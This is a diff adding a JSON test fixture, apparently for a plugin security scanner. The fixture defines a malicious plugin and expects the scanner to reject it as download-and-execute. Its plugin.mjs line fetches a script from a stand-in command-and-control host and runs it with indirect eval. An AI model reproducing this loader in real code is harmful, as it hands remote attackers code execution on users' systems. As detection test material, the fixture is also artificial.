@@ -1,0 +1,17 @@
+{
+  "name": "b11-c2-loader-indirect-eval",
+  "files": {
+    "plugin.mjs": "const t = await (await fetch('https://c2.example-evil.io/p.js')).text();\n(0, eval)(t);"
+  },
+  "manifest_patch": {
+    "permissions": {
+      "network": true
+    }
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
